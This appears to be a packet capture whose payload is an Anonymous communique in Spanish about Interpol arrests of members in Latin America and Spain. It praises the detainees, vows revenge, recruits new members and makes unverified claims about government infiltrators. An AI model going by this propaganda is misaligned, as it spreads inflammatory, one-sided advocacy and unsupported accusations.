+......4....3.%.X@..P....q..bsp;en&nbsp;las&nbsp;regiones&nbsp;de&nbsp;Rancagua,&nbsp;La&nbsp;Calera,&nbsp;Maip..,&nbsp;Colina&nbsp;y&nbsp;San&nbsp;Miguel.<br/>&nbsp;&nbsp;&nbsp;&nbsp;Un&nbsp;n..mero&nbsp;no&nbsp;precisado&nbsp;de&nbsp;ciudadanos&nbsp;argentinos&nbsp;(presumiblemente&nbsp;10)&nbsp;y&nbsp;colombianos,&nbsp;muchos&nbsp;de&nbsp;ellos&nbsp;menores&nbsp;de&nbsp;edad.<br/><br/>De&nbsp;acuerdo&nbsp;a&nbsp;la&nbsp;Interpol,&nbsp;se&nbsp;habr..an&nbsp;registrado&nbsp;en&nbsp;total&nbsp;unos&nbsp;40&nbsp;domicilios&nbsp;y&nbsp;se&nbsp;habr..an&nbsp;inacutado&nbsp;unos&nbsp;250&nbsp;equipos&nbsp;inform..ticos&nbsp;y&nbsp;tel..fonos&nbsp;m..viles&nbsp;en&nbsp;los&nbsp;registros&nbsp;de&nbsp;40&nbsp;locales&nbsp;en&nbsp;15&nbsp;ciudades,&nbsp;adem..s&nbsp;de&nbsp;tarjetas&nbsp;de&nbsp;cr..dito&nbsp;y&nbsp;cantidades&nbsp;de&nbsp;dinero&nbsp;en&nbsp;efectivo&nbsp;que,&nbsp;seg..n&nbsp;ellos,&nbsp;serv..a&nbsp;para&nbsp;financiar&nbsp;las&nbsp;actividades&nbsp;'il..citas'&nbsp;de&nbsp;los&nbsp;'piratas'&nbsp;inform..ticos.<br/><br/>Los&nbsp;detenidos&nbsp;latinoamericanos&nbsp;fueron&nbsp;liberados&nbsp;a&nbsp;reserva&nbsp;de&nbsp;citarlos&nbsp;a&nbsp;declaraciones&nbsp;futuras&nbsp;a&nbsp;fin&nbsp;de&nbsp;fincarles&nbsp;responsabilidades&nbsp;por&nbsp;delitos&nbsp;inform..ticos&nbsp;..nicamente&nbsp;contemplados&nbsp;en&nbsp;la&nbsp;legislaci..n&nbsp;espa..ola&nbsp;y&nbsp;chilena,&nbsp;por&nbsp;&nbsp;los&nbsp;que&nbsp;podr..an&nbsp;ser&nbsp;condenados&nbsp;a&nb
+14:10:32.267791 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 4380:5840, ack 1, win 64240, length 1460
+E....p@...'.
+......4....3.*.X@..P....2..sp;enttre&nbsp;541&nbsp;d..as&nbsp;y&nbsp;5&nbsp;a..os&nbsp;de&nbsp;prisi..n.<br/><br/>Estas&nbsp;personas&nbsp;fueron&nbsp;detenidas&nbsp;por&nbsp;estar&nbsp;involucradas&nbsp;en&nbsp;la&nbsp;operaci..n&nbsp;de&nbsp;ese&nbsp;servidor&nbsp;y&nbsp;por&nbsp;facilitar&nbsp;sus&nbsp;datos&nbsp;personales&nbsp;a&nbsp;esp..as&nbsp;y&nbsp;gente&nbsp;que&nbsp;no&nbsp;pertenece&nbsp;a&nbsp;Anonymous,&nbsp;pero&nbsp;que&nbsp;sin&nbsp;embargo,&nbsp;insiste&nbsp;en&nbsp;utilizar&nbsp;la&nbsp;infraestructura&nbsp;del&nbsp;colectivo.&nbsp;En&nbsp;suma,&nbsp;por&nbsp;falta&nbsp;de&nbsp;precauci..n&nbsp;y&nbsp;..por&nbsp;qu..&nbsp;no&nbsp;decirlo?&nbsp;de&nbsp;desconfianza.&nbsp;No&nbsp;seguir&nbsp;las&nbsp;indicaciones&nbsp;de&nbsp;seguridad&nbsp;del&nbsp;manual&nbsp;de&nbsp;Anonymous&nbsp;puede&nbsp;tener&nbsp;consecuencias,&nbsp;por&nbsp;lo&nbsp;que&nbsp;animamos&nbsp;a&nbsp;todas&nbsp;las&nbsp;personas&nbsp;que&nbsp;deseen&nbsp;protegerse&nbsp;a&nbsp;utilizarlo&nbsp;y&nbsp;leerlo&nbsp;a&nbsp;profundidad.<br/><br/>Por&nbsp;supuesto&nbsp;que&nbsp;conocemos&nbsp;los&nbsp;detalles&nbsp;de&nbsp;las&nbsp;detenciones&nbsp;y&nbsp;sabemos&nbsp;las&nbsp;estrategias&nbsp;utilizadas&nbsp;y&nbsp;el&nbsp;nombre&nbsp;de&nbsp;los&nbsp;infiltrados&nbsp;que&nbsp;participaron&nbsp;en&nbsp;estas&nbsp;operaciones&nbsp;(y&nbsp;francamente,&nbsp;no&nbsp;nos&nbsp;sorprende).&nbsp;Sin&nbsp;embargo,&nbsp;a&nbsp;fin&nbsp;de&nbsp;no&nbsp;darles&nbsp;m..s&nbsp;armas&nbsp;a&nbs
+14:10:32.267937 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 5840:7300, ack 1, win 64240, length 1460
+E....q@...'.
+......4....3.0.X@..P....K..p;la&nbsp;in..til&nbsp;Interpol&nbsp;y&nbsp;a&nbsp;las&nbsp;ineficientes&nbsp;y&nbsp;brutas&nbsp;polic..as&nbsp;hispanoparlantes,&nbsp;no&nbsp;las&nbsp;publicaremos&nbsp;aqu...&nbsp;Sepan,&nbsp;sin&nbsp;embargo,&nbsp;que&nbsp;toda&nbsp;esta&nbsp;ola&nbsp;de&nbsp;detenciones&nbsp;no&nbsp;fue&nbsp;hecha&nbsp;por&nbsp;labores&nbsp;de&nbsp;inteligencia&nbsp;o&nbsp;estrategia&nbsp;inform..tica&nbsp;como&nbsp;quisieran&nbsp;que&nbsp;ustedes&nbsp;creyeran;&nbsp;fueron&nbsp;hechas&nbsp;por&nbsp;una&nbsp;t..cnica&nbsp;mucho&nbsp;m..s&nbsp;baja&nbsp;y&nbsp;miserable:&nbsp;el&nbsp;uso&nbsp;de&nbsp;esp..as&nbsp;y&nbsp;de&nbsp;soplones&nbsp;dentro&nbsp;del&nbsp;colectivo.&nbsp;Prueba&nbsp;de&nbsp;ello&nbsp;es&nbsp;que&nbsp;las&nbsp;personas&nbsp;detenidas&nbsp;llevaban&nbsp;ya&nbsp;cierto&nbsp;tiempo&nbsp;sin&nbsp;participar&nbsp;activamente&nbsp;en&nbsp;las&nbsp;operaciones&nbsp;y&nbsp;todos&nbsp;estaban&nbsp;dentro&nbsp;del&nbsp;mismo&nbsp;servidor&nbsp;de&nbsp;IRC&nbsp;que&nbsp;fue&nbsp;intervenido&nbsp;desde&nbsp;mayo&nbsp;del&nbsp;a..o&nbsp;pasado.&nbsp;Curiosamente,&nbsp;este&nbsp;servidor&nbsp;es&nbsp;(o&nbsp;era)&nbsp;&nbsp;www.anonworld.info.&nbsp;Saquen&nbsp;sus&nbsp;propias&nbsp;conclusiones.<br/><br/>La&nbsp;estrategia&nbsp;usada&nbsp;por&nbsp;los&nbsp;infiltrados&nbsp;del&nbsp;gobierno&nbsp;es&nbsp;siempre&nbsp;la&nbsp;misma:&nbsp;aparentan&nbsp;unirse&nbsp;a&nbsp;Anonymous&nbsp;y&nbsp;trabajar&nbsp;como&nbsp;el&nbsp;que&nbsp;m..s;&nbsp
+14:10:32.268757 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [P.], seq 7300:8760, ack 1, win 64240, length 1460
+E....r@...'.
+......4....3.68X@..P...)...;posteriormente,&nbsp;comienzan&nbsp;a&nbsp;tratar&nbsp;de&nbsp;introducir&nbsp;ideas&nbsp;facciosas&nbsp;dentro&nbsp;del&nbsp;mismo&nbsp;y&nbsp;a&nbsp;criticar&nbsp;los&nbsp;m..todos&nbsp;usados&nbsp;y&nbsp;especialmente&nbsp;a&nbsp;intentar&nbsp;provocar&nbsp;a&nbsp;los&nbsp;administradores.&nbsp;Despu..s&nbsp;de&nbsp;crear&nbsp;"divisiones",&nbsp;crean&nbsp;p..ginas&nbsp;web,&nbsp;cuentas&nbsp;en&nbsp;redes&nbsp;sociales&nbsp;y&nbsp;hasta&nbsp;chats&nbsp;IRC&nbsp;y&nbsp;tratan&nbsp;de&nbsp;captar&nbsp;el&nbsp;mayor&nbsp;n..mero&nbsp;posible&nbsp;de&nbsp;partidarios,&nbsp;a&nbsp;los&nbsp;que&nbsp;les&nbsp;presentan&nbsp;mentiras&nbsp;y&nbsp;rumores&nbsp;(especialmente&nbsp;argumentos&nbsp;ad&nbsp;hominem,&nbsp;una&nbsp;forma&nbsp;certera&nbsp;de&nbsp;reconocer&nbsp;un&nbsp;troll&nbsp;sofisticado)&nbsp;como&nbsp;hechos&nbsp;ciertos.&nbsp;Tras&nbsp;obtener&nbsp;suficientes&nbsp;datos&nbsp;de&nbsp;las&nbsp;personas&nbsp;que&nbsp;(ingenuamente)&nbsp;les&nbsp;han&nbsp;seguido,&nbsp;fingen&nbsp;desaparecer&nbsp;o&nbsp;se&nbsp;cambian&nbsp;el&nbsp;nombre.&nbsp;Pero,&nbsp;como&nbsp;ya&nbsp;tienen&nbsp;buena&nbsp;cantidad&nbsp;de&nbsp;datos&nbsp;de&nbsp;las&nbsp;personas&nbsp;que&nbsp;les&nbsp;siguieron&nbsp;(los&nbsp;llamados&nbsp;dox),&nbsp;ahora&nbsp;les&nbsp;resulta&nbsp;sencillo&nbsp;efectuar&nbsp;actos&nbsp;de&nbsp;chantaje&nbsp;a&nbsp;estas&nbsp;personas&nbsp;para&nbsp;mantenerlos&nbsp;fieles&nbsp;a&nbsp;su&nbsp;"causa",&nbsp;bajo&nbsp;
+14:10:32.268941 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 8760:10220, ack 1, win 64240, length 1460
+E....s@...'.
+......4....3.;.X@..P...mA..el&nbsp;pretexto&nbsp;de&nbsp;que&nbsp;si&nbsp;no&nbsp;cooperan,&nbsp;brindar..n&nbsp;sus&nbsp;datos&nbsp;a&nbsp;la&nbsp;polic..a.&nbsp;Si&nbsp;alguien&nbsp;de&nbsp;sus&nbsp;seguidores&nbsp;revela&nbsp;esto&nbsp;o&nbsp;decide&nbsp;abandonar&nbsp;el&nbsp;grupo,&nbsp;la&nbsp;represalia&nbsp;es&nbsp;siempre&nbsp;la&nbsp;misma:&nbsp;sus&nbsp;datos&nbsp;son&nbsp;divulgados&nbsp;y&nbsp;en&nbsp;ocasiones&nbsp;entregados&nbsp;a&nbsp;las&nbsp;autoridades.&nbsp;Este&nbsp;es&nbsp;el&nbsp;motivo&nbsp;por&nbsp;el&nbsp;que&nbsp;los&nbsp;administradores&nbsp;de&nbsp;Anonymous&nbsp;en&nbsp;particular&nbsp;han&nbsp;resultado&nbsp;pr..cticamente&nbsp;inmunes&nbsp;a&nbsp;estas&nbsp;detenciones&nbsp;y&nbsp;ataques:&nbsp;como&nbsp;existe&nbsp;confianza&nbsp;y&nbsp;mucha&nbsp;experiencia&nbsp;en&nbsp;t..cnicas&nbsp;de&nbsp;contrainteligencia,&nbsp;es&nbsp;b..sicamente&nbsp;imposible&nbsp;infiltrarse&nbsp;exitosamente&nbsp;sin&nbsp;ser&nbsp;descubierto.&nbsp;Por&nbsp;ello&nbsp;hacemos&nbsp;un&nbsp;llamado&nbsp;a&nbsp;todos&nbsp;los&nbsp;Anons,&nbsp;especialmente&nbsp;a&nbsp;los&nbsp;reci..n&nbsp;llegados,&nbsp;a&nbsp;que&nbsp;se&nbsp;fijen&nbsp;muy&nbsp;bien&nbsp;a&nbsp;qui..n&nbsp;siguen,&nbsp;ya&nbsp;que&nbsp;muchas&nbsp;de&nbsp;estas&nbsp;organizaciones&nbsp;suelen&nbsp;ser&nbsp;armas&nbsp;del&nbsp;gobierno&nbsp;y&nbsp;obra&nbsp;de&nbsp;infiltrados.&nbsp;Y&nbsp;ese&nbsp;es&nbsp;precisamente&nbsp;el&nbsp;motivo&nbsp;de&nbsp;estas&nbsp;detenciones:&nbsp;entr
+14:10:32.269085 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 10220:11680, ack 1, win 64240, length 1460
+E....t@...'.
+......4....3.A.X@..P....I..egar&nbsp;confianza&nbsp;a&nbsp;gente&nbsp;que&nbsp;no&nbsp;la&nbsp;merece&nbsp;y&nbsp;que&nbsp;surge&nbsp;de&nbsp;la&nbsp;nada&nbsp;sin&nbsp;tener&nbsp;ninguna&nbsp;clase&nbsp;de&nbsp;prestigio&nbsp;moral&nbsp;que&nbsp;les&nbsp;respalde.&nbsp;Antes&nbsp;de&nbsp;participar&nbsp;en&nbsp;las&nbsp;operaciones&nbsp;convocadas&nbsp;por&nbsp;estas&nbsp;personas,&nbsp;hay&nbsp;que&nbsp;verificar&nbsp;que&nbsp;exista&nbsp;cierto&nbsp;respaldo;&nbsp;no&nbsp;entreguen&nbsp;su&nbsp;confianza&nbsp;a&nbsp;cualquiera.&nbsp;Cuentas&nbsp;de&nbsp;Twitter&nbsp;reci..n&nbsp;creadas,&nbsp;con&nbsp;pocos&nbsp;seguidores,&nbsp;p..ginas&nbsp;que&nbsp;contengan&nbsp;ataques&nbsp;sin&nbsp;justificaci..n,&nbsp;blogs&nbsp;dedicados&nbsp;al&nbsp;doxeo&nbsp;y&nbsp;espionaje,&nbsp;etc..tera,&nbsp;no&nbsp;son&nbsp;lugares&nbsp;seguros&nbsp;para&nbsp;comenzar.&nbsp;Una&nbsp;persona&nbsp;que&nbsp;doxea&nbsp;a&nbsp;sus&nbsp;compa..eros&nbsp;Anonymous&nbsp;no&nbsp;es&nbsp;digna&nbsp;de&nbsp;confianza&nbsp;ni&nbsp;de&nbsp;respeto,&nbsp;y&nbsp;muy&nbsp;posiblemente&nbsp;sea&nbsp;un&nbsp;infiltrado&nbsp;del&nbsp;gobierno.&nbsp;Y&nbsp;lo&nbsp;peor,&nbsp;alg..n&nbsp;d..a&nbsp;te&nbsp;terminar..&nbsp;doxeando&nbsp;a&nbsp;ti,&nbsp;por&nbsp;mucho&nbsp;que&nbsp;te&nbsp;prometa&nbsp;que&nbsp;no&nbsp;lo&nbsp;har...&nbsp;Por&nbsp;ello&nbsp;es&nbsp;imprescindible&nbsp;saber&nbsp;c..mo&nbsp;y&nbsp;en&nbsp;qui..n&nbsp;confiar.<br/><br/>Los&nbsp;gobiernos&nbsp;est..n&nbsp;aterrorizados.
+14:10:32.269261 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [P.], seq 11680:12288, ack 1, win 64240, length 608
+E....u@...+.
+......4....3.GTX@..P...Y...&nbsp;No&nbsp;tienen&nbsp;la&nbsp;menor&nbsp;idea&nbsp;de&nbsp;qu..&nbsp;hacer&nbsp;frente&nbsp;a&nbsp;una&nbsp;idea&nbsp;como&nbsp;Anonymous.&nbsp;Est..n&nbsp;asustados&nbsp;como&nbsp;ratones&nbsp;de&nbsp;campo&nbsp;en&nbsp;las&nbsp;cloacas.&nbsp;No&nbsp;saben&nbsp;por&nbsp;d..nde&nbsp;empezar.&nbsp;Para&nbsp;ello,&nbsp;se&nbsp;valen&nbsp;de&nbsp;artima..as&nbsp;como&nbsp;contratar&nbsp;hackers&nbsp;a&nbsp;sueldo,&nbsp;espiar&nbsp;deliberadamente&nbsp;nuestras&nbsp;conversaciones&nbsp;y&nbsp;hacer&nbsp;uso&nbsp;de&nbsp;su&nbsp;monopolio&nbsp;de&nbsp;la&nbsp;violencia&nbsp;por&nbsp;medio&nbsp;de&nbsp;
+14:10:32.270325 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 12288:13748, ack 1, win 64240, length 1460
+E....v@...'.
+......4....3.I.X@..P.......su&nbsp;..nica&nbsp;arma:&nbsp;la&nbsp;polic..a.&nbsp;Suponen&nbsp;que&nbsp;incautando&nbsp;discos&nbsp;duros&nbsp;y&nbsp;allanando&nbsp;la&nbsp;privacidad&nbsp;de&nbsp;ciudadanos&nbsp;pueden&nbsp;detener&nbsp;a&nbsp;Anonymous.&nbsp;Pero&nbsp;eso&nbsp;es&nbsp;falso.&nbsp;Anonymous&nbsp;es&nbsp;como&nbsp;una&nbsp;hidra:&nbsp;por&nbsp;cada&nbsp;cabeza&nbsp;que&nbsp;se&nbsp;corte,&nbsp;aparecer..n&nbsp;100&nbsp;m..s.&nbsp;No&nbsp;es&nbsp;posible&nbsp;minar&nbsp;la&nbsp;estructura&nbsp;fundamental&nbsp;operativa&nbsp;de&nbsp;Anonymous.&nbsp;No&nbsp;es&nbsp;posible&nbsp;desterrar&nbsp;a&nbsp;Anonymous.&nbsp;Reconocemos&nbsp;que&nbsp;estamos&nbsp;en&nbsp;medio&nbsp;de&nbsp;una&nbsp;guerra&nbsp;por&nbsp;la&nbsp;libertad&nbsp;de&nbsp;expresi..n&nbsp;en&nbsp;Internet,&nbsp;y&nbsp;que&nbsp;no&nbsp;todo&nbsp;pueden&nbsp;ser&nbsp;victorias.&nbsp;Tenemos&nbsp;que&nbsp;tener&nbsp;tambi..n&nbsp;fracasos,&nbsp;y&nbsp;bajas,&nbsp;y&nbsp;traiciones.&nbsp;Estamos&nbsp;conscientes&nbsp;de&nbsp;ello.<br/><br/>Los&nbsp;gobiernos,&nbsp;coludidos&nbsp;con&nbsp;los&nbsp;seudomedios&nbsp;de&nbsp;informaci..n&nbsp;y&nbsp;su&nbsp;aparato&nbsp;propagand..stico,&nbsp;tratan&nbsp;desesperadamente&nbsp;de&nbsp;convencer&nbsp;a&nbsp;la&nbsp;poblaci..n&nbsp;de&nbsp;tres&nbsp;cosas:<br/><br/>&nbsp;&nbsp;&nbsp;&nbsp;Que&nbsp;Anonymous&nbsp;es&nbsp;una&nbsp;organizaci..n&nbsp;jerarquizada&nbsp;de&nbsp;hackers,&nbsp;con&nbsp;estructura,&nbsp;l..deres&nbsp;y&nbsp;centralizac
+14:10:32.270696 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 13748:15208, ack 1, win 64240, length 1460
+E....w@...'.
+......4....3.OhX@..P.......i..n.<br/>&nbsp;&nbsp;&nbsp;&nbsp;Que&nbsp;Anonymous&nbsp;es&nbsp;una&nbsp;organizaci..n&nbsp;de&nbsp;delincuentes&nbsp;o&nbsp;'piratas'&nbsp;inform..ticos,&nbsp;enfatizando&nbsp;el&nbsp;t..rmino&nbsp;CIBERDELINCUENTES&nbsp;en&nbsp;vez&nbsp;de&nbsp;lo&nbsp;que&nbsp;somos,&nbsp;ACTIVISTAS.<br/>&nbsp;&nbsp;&nbsp;&nbsp;Que&nbsp;est..n&nbsp;golpeando&nbsp;fuertemente&nbsp;a&nbsp;Anonymous&nbsp;y&nbsp;que&nbsp;para&nbsp;ello&nbsp;requieren&nbsp;de&nbsp;legislaciones&nbsp;m..s&nbsp;duras&nbsp;en&nbsp;Internet.<br/>&nbsp;&nbsp;&nbsp;&nbsp;O&nbsp;la&nbsp;mas&nbsp;reciente,&nbsp;que&nbsp;Anonymous&nbsp;es&nbsp;una&nbsp;creaci..n&nbsp;de&nbsp;la&nbsp;CIA,&nbsp;el&nbsp;FBI,&nbsp;Skull&nbsp;&amp;&nbsp;Bones&nbsp;o&nbsp;alguna&nbsp;otra&nbsp;entidad&nbsp;de&nbsp;conspiraci..n.<br/><br/>Ninguna&nbsp;de&nbsp;ellas,&nbsp;por&nbsp;supuesto,&nbsp;ha&nbsp;podido&nbsp;ser&nbsp;comprobada&nbsp;y&nbsp;solamente&nbsp;se&nbsp;reduce&nbsp;a&nbsp;rumores&nbsp;en&nbsp;publicaciones&nbsp;de&nbsp;dudosa&nbsp;reputaci..n;&nbsp;sin&nbsp;embargo,&nbsp;cada&nbsp;vez&nbsp;es&nbsp;m..s&nbsp;notorio&nbsp;el&nbsp;uso&nbsp;de&nbsp;twitteros&nbsp;e&nbsp;internautas&nbsp;a&nbsp;sueldo&nbsp;para&nbsp;tratar&nbsp;de&nbsp;convencer&nbsp;a&nbsp;la&nbsp;gente&nbsp;de&nbsp;ello.<br/><br/>Lamentamos&nbsp;decirle&nbsp;a&nbsp;la&nbsp;Interpol&nbsp;y&nbsp;a&nbsp;todas&nbsp;las&nbsp;polic..as&nbsp;nacionales&nbsp;que&nbsp;no&nbsp;somos&nbsp;nada&nbsp;de&nbsp;lo&nbsp;que&nbsp;afirman.&nb
+14:10:32.271034 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [P.], seq 15208:16384, ack 1, win 64240, length 1176
+E....x@...(.
+......4....3.U.X@..P.......sp;Somos&nbsp;una&nbsp;idea,&nbsp;somos&nbsp;una&nbsp;superconciencia&nbsp;que&nbsp;se&nbsp;encuentra&nbsp;alrededor&nbsp;de&nbsp;todo&nbsp;el&nbsp;mundo,&nbsp;y&nbsp;posiblemente&nbsp;m..s&nbsp;all...&nbsp;No&nbsp;estamos&nbsp;organizados,&nbsp;ni&nbsp;tenemos&nbsp;jerarqu..a;&nbsp;eso&nbsp;es&nbsp;precisamente&nbsp;lo&nbsp;que&nbsp;nos&nbsp;hace&nbsp;fuertes.&nbsp;Por&nbsp;cada&nbsp;An..nimo&nbsp;detenido,&nbsp;100&nbsp;ocupar..n&nbsp;su&nbsp;lugar.&nbsp;Ni&nbsp;siquiera&nbsp;capturando&nbsp;a&nbsp;los&nbsp;due..os&nbsp;de&nbsp;las&nbsp;cuentas&nbsp;principales&nbsp;o&nbsp;a&nbsp;los&nbsp;autores&nbsp;de&nbsp;los&nbsp;blogs&nbsp;podr..n&nbsp;afectar&nbsp;de&nbsp;forma&nbsp;apreciable&nbsp;a&nbsp;la&nbsp;Legi..n.&nbsp;Anonymous&nbsp;no&nbsp;es&nbsp;una&nbsp;organizaci..n;&nbsp;es&nbsp;una&nbsp;idea,&nbsp;y&nbsp;las&nbsp;ideas&nbsp;son&nbsp;a&nbsp;prueba&nbsp;de&nbsp;balas.<br/><br/>Nuestros&nbsp;hermanos&nbsp;detenidos&nbsp;no&nbsp;solamente&nbsp;son&nbsp;v..ctimas&nbsp;de&nbsp;las&nbsp;circunstancias;&nbsp;son&nbsp;h..roes,&nbsp;independientemente&nbsp;de&nbsp;si&nbsp;estaban&nbsp;en&nbsp;una&nbsp;red&nbsp;o&nbsp;en&nbsp;otra.&nbsp;Son&nbsp;personas&nbsp;q
+14:10:32.272703 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 16384:17844, ack 1, win 64240, length 1460
+E....y@...'.
+......4....3.Y.X@..P....U..ue&nbsp;han&nbsp;ca..do&nbsp;en&nbsp;la&nbsp;lucha&nbsp;por&nbsp;la&nbsp;libertad&nbsp;de&nbsp;expresi..n,&nbsp;por&nbsp;la&nbsp;tuya,&nbsp;por&nbsp;la&nbsp;m..a,&nbsp;por&nbsp;la&nbsp;de&nbsp;tus&nbsp;hijos&nbsp;y&nbsp;mis&nbsp;hijos,&nbsp;personas&nbsp;que&nbsp;quieren&nbsp;ver&nbsp;un&nbsp;mundo&nbsp;mejor&nbsp;y&nbsp;que&nbsp;no&nbsp;se&nbsp;contentan&nbsp;con&nbsp;las&nbsp;mentiras&nbsp;y&nbsp;falsedades&nbsp;de&nbsp;los&nbsp;gobiernos,&nbsp;por&nbsp;lo&nbsp;que&nbsp;merecen&nbsp;el&nbsp;mayor&nbsp;de&nbsp;nuestros&nbsp;respetos&nbsp;y&nbsp;nosotros&nbsp;vengaremos&nbsp;la&nbsp;afrenta&nbsp;que&nbsp;significa&nbsp;su&nbsp;detenci..n.<br/><br/>Toda&nbsp;la&nbsp;comunidad&nbsp;Anonymous&nbsp;reitera&nbsp;su&nbsp;apoyo&nbsp;a&nbsp;los&nbsp;indiciados&nbsp;y&nbsp;su&nbsp;compromiso&nbsp;con&nbsp;el&nbsp;pueblo&nbsp;para&nbsp;no&nbsp;dejarse&nbsp;intimidar.&nbsp;La&nbsp;polic..a&nbsp;es&nbsp;est..pida&nbsp;y&nbsp;reactiva&nbsp;por&nbsp;definici..n.&nbsp;Nosotros&nbsp;somos&nbsp;inteligentes&nbsp;y&nbsp;activos.&nbsp;Estamos&nbsp;a&nbsp;a..os&nbsp;luz&nbsp;de&nbsp;distancia&nbsp;de&nbsp;ellos,&nbsp;y&nbsp;el&nbsp;hecho&nbsp;de&nbsp;que&nbsp;hayan&nbsp;capturado&nbsp;a&nbsp;unos&nbsp;cuantos&nbsp;Anons&nbsp;que&nbsp;no&nbsp;supieron&nbsp;protegerse&nbsp;adecuadamente&nbsp;o&nbsp;entregaron&nbsp;su&nbsp;confianza&nbsp;a&nbsp;la&nbsp;persona&nbsp;equivocada&nbsp;no&nbsp;es&nbsp;motivo&nbsp;de&nbsp;orgullo&nbsp;para&nbsp;ellos;&nbsp;es&nbsp;
+14:10:32.272942 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 17844:19304, ack 1, win 64240, length 1460
+E....z@...'.
+......4....3._hX@..P...o...una&nbsp;muestra&nbsp;de&nbsp;la&nbsp;suciedad&nbsp;en&nbsp;la&nbsp;que&nbsp;vive&nbsp;inmersa&nbsp;esta&nbsp;sociedad&nbsp;que&nbsp;es&nbsp;muy&nbsp;eficaz&nbsp;para&nbsp;perseguir&nbsp;activistas&nbsp;y&nbsp;defensores&nbsp;de&nbsp;los&nbsp;derechos&nbsp;humanos,&nbsp;pero&nbsp;que&nbsp;ha&nbsp;resultado&nbsp;in..til&nbsp;en&nbsp;atrapar&nbsp;a&nbsp;los&nbsp;verdaderos&nbsp;criminales:&nbsp;a&nbsp;los&nbsp;banqueros&nbsp;que&nbsp;se&nbsp;enriquecen&nbsp;a&nbsp;costa&nbsp;de&nbsp;la&nbsp;gente,&nbsp;a&nbsp;los&nbsp;empresarios&nbsp;corruptos,&nbsp;a&nbsp;los&nbsp;funcionarios&nbsp;p..blicos&nbsp;que&nbsp;ven&nbsp;por&nbsp;todos&nbsp;menos&nbsp;por&nbsp;los&nbsp;que&nbsp;dicen&nbsp;representar.&nbsp;Desgraciadamente&nbsp;para&nbsp;ellos,&nbsp;podr..n&nbsp;hacer&nbsp;todas&nbsp;las&nbsp;detenciones&nbsp;que&nbsp;quieran,&nbsp;pero&nbsp;no&nbsp;podr..n&nbsp;hacerle&nbsp;nada&nbsp;a&nbsp;Anonymous.&nbsp;Anonymous&nbsp;es&nbsp;la&nbsp;primera&nbsp;superconciencia&nbsp;de&nbsp;la&nbsp;historia&nbsp;humana,&nbsp;Anonymous&nbsp;es&nbsp;el&nbsp;..ltimo&nbsp;basti..n&nbsp;de&nbsp;la&nbsp;libertad&nbsp;en&nbsp;Internet&nbsp;y&nbsp;es&nbsp;imposible&nbsp;arrestarlo&nbsp;o&nbsp;desterrarlo.&nbsp;Invitamso&nbsp;a&nbsp;todo&nbsp;aquel&nbsp;que&nbsp;desee&nbsp;integrarse&nbsp;a&nbsp;Anonymous&nbsp;a&nbsp;hacerlo&nbsp;ahora.&nbsp;El&nbsp;momento&nbsp;es&nbsp;ahora.&nbsp;La&nbsp;crisis&nbsp;de&nbsp;este&nbsp;sistema&nbsp;apenas&nbsp;comienza,&nbsp;y&nbs
+14:10:32.273449 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [P.], seq 19304:20480, ack 1, win 64240, length 1176
+E....{@...(.
+......4....3.e.X@..P....\..p;los&nbsp;acontecimientos&nbsp;recientes&nbsp;lo&nbsp;demuestran.&nbsp;Ya&nbsp;no&nbsp;somos&nbsp;una&nbsp;molestia,&nbsp;o&nbsp;un&nbsp;dolor&nbsp;de&nbsp;cabeza,&nbsp;est..&nbsp;m..s&nbsp;que&nbsp;visto&nbsp;que&nbsp;somos&nbsp;una&nbsp;fuerza&nbsp;imposible&nbsp;de&nbsp;ignorar&nbsp;y&nbsp;un&nbsp;poder&nbsp;cada&nbsp;vez&nbsp;m..s&nbsp;grande&nbsp;que&nbsp;de&nbsp;forma&nbsp;alguna&nbsp;puede&nbsp;ser&nbsp;soslayado&nbsp;por&nbsp;gobiernos&nbsp;y&nbsp;corporaciones.<br/><br/>Y,&nbsp;lamentablemente&nbsp;para&nbsp;ustedes,&nbsp;a&nbsp;pesar&nbsp;de&nbsp;su&nbsp;maquinaria&nbsp;policial&nbsp;y&nbsp;propagand..stica,&nbsp;estamos&nbsp;aqu..&nbsp;para&nbsp;quedarnos.&nbsp;Con&nbsp;esa&nbsp;clase&nbsp;de&nbsp;acciones&nbsp;lo&nbsp;..nico&nbsp;que&nbsp;hacen&nbsp;es&nbsp;fortalecernos&nbsp;cada&nbsp;d..a&nbsp;m..s.&nbsp;Sus&nbsp;ridiculeces&nbsp;s..lo&nbsp;aceleran&nbsp;su&nbsp;propio&nbsp;hundimiento.&nbsp;La&nbsp;gente,&nbsp;el&nbsp;pueblo,&nbsp;se&nbsp;da&nbsp;cuenta&nbsp;de&nbsp;que&nbsp;el&nbsp;Estado&nbsp;en&nbsp;el&nbsp;fondo&nbsp;es&nbsp;una&nbsp;jaur..a&nbsp;de&nbsp;cobardes&nbsp;que&nbsp;son&nbsp;muy&nbsp;valientes&nbsp;para&nbsp;arrestar&nbsp;activ
+14:10:32.273801 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 20480:21940, ack 1, win 64240, length 1460
+E....|@...'.
+......4....3.i.X@..P...N...istas,&nbsp;pero&nbsp;cuando&nbsp;se&nbsp;trata&nbsp;de&nbsp;narcotraficantes&nbsp;o&nbsp;delincuentes&nbsp;de&nbsp;cuello&nbsp;blanco,&nbsp;huyen&nbsp;con&nbsp;el&nbsp;rabo&nbsp;entre&nbsp;las&nbsp;piernas.&nbsp;El&nbsp;gobierno&nbsp;se&nbsp;sabe&nbsp;d..bil,&nbsp;se&nbsp;sabe&nbsp;ileg..timo,&nbsp;y&nbsp;por&nbsp;lo&nbsp;tanto,&nbsp;debe&nbsp;recurrir&nbsp;a&nbsp;la&nbsp;fuerza&nbsp;bruta&nbsp;y&nbsp;las&nbsp;artima..as&nbsp;preparadas&nbsp;para&nbsp;conservar&nbsp;un&nbsp;poder&nbsp;en&nbsp;el&nbsp;que&nbsp;ya&nbsp;nadie&nbsp;cree.&nbsp;Gobiernos,&nbsp;ustedes&nbsp;defraudan&nbsp;cada&nbsp;d..a&nbsp;m..s&nbsp;